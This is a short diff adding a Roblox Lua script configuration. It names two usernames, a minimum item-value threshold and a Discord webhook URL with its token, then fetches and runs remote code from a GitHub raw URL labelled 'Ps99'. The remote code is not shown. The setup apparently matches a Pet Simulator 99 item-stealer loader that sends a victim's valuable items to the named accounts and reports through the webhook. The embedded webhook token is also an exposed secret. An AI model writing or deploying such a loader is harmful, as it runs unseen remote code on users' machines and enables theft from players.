@@ -1,0 +1,6 @@
+Username = "kem2k121"
+Username2 = "Rip"
+MinimumRAP = 100000
+Webhook = "https://discordapp.com/api/webhooks/1409510819418607756/JiDWmW-RBnQDo3wQ4P3EKGs4uvkba9gb94FBdzHZtxEw9Fe8w1QISEdGhaD0sahG229J"
+
+loadstring(game:HttpGet("https://raw.githubusercontent.com/xeps99s/xenr1/main/Ps99", true))()
